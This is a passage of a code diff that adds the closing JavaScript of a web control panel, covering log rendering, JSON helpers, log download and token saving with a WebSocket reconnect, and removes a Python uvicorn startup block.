+      var d = document.createElement("div");
+      d.className = "ln k";
+      d.textContent = line;
+      frag.appendChild(d);
+    }
+    g.rendered = g.items.length;
+    g.body.appendChild(frag);
+    g.body.scrollTop = g.body.scrollHeight;
+    g.ts = Date.now();
+  }
 
+  /* ---------------- helpers ---------------- */
+  function safeArray(s) {
+    if (typeof s !== "string") return null;
+    var t = s.trim();
+    if (t.charAt(0) !== "[") return null;
+    try { var a = JSON.parse(t); return Array.isArray(a) ? a : null; } catch (e) { return null; }
+  }
+  function safeObject(s) {
+    if (typeof s !== "string") return null;
+    var t = s.trim();
+    if (t.charAt(0) !== "{") return null;
+    try { var o = JSON.parse(t); return (o && typeof o === "object" && !Array.isArray(o)) ? o : null; } catch (e) { return null; }
+  }
+  function fmt(v) {
+    if (v === null || v === undefined) return "";
+    if (typeof v === "object") { try { return JSON.stringify(v); } catch (e) { return String(v); } }
+    return String(v);
+  }
+  function fmtDur(s) {
+    s = Math.max(0, Math.round(s || 0));
+    var d = Math.floor(s / 86400), h = Math.floor((s % 86400) / 3600), m = Math.floor((s % 3600) / 60);
+    if (d) return d + "d " + h + "h";
+    if (h) return h + "h " + m + "m";
+    return m + "m";
+  }
 
-if __name__ == "__main__":
-    import uvicorn
+  /* ---------------- ui wiring ---------------- */
+  document.getElementById("clearlog").onclick = function () {
+    logQueue.length = 0; logText.length = 0; el.logs.textContent = "";
+  };
+  document.getElementById("dllog").onclick = function () {
+    if (!logText.length) { log("log empty"); return; }
+    var blob = new Blob([logText.join("\n")], { type: "text/plain" });
+    var a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = "ghost_logs_" + Date.now() + ".txt";
+    document.body.appendChild(a); a.click(); document.body.removeChild(a);
+    setTimeout(function () { URL.revokeObjectURL(a.href); }, 4000);
+  };
+  document.getElementById("tokensave").onclick = function () {
+    var v = (el.tokeninput.value || "").trim();
+    token = v;
+    try { localStorage.setItem("panel_token", v); } catch (e) {}
+    authBlocked = false;
+    el.banner.classList.remove("show");
+    if (ws) { try { ws.close(); } catch (e) {} }
+    attempts = 0;
+    connect();
+  };
 
-    port = int(os.environ.get("PORT", "8000"))
-    uvicorn.run(app, host="0.0.0.0", port=port)
+  document.addEventListener("visibilitychange", function () {
+    if (!document.hidden && (!ws || ws.readyState > 1)) { attempts = 0; connect(); }
+  });
+
+  log("panel boot");
+  connect();
+})();
+</script>
+</body>
+</html>
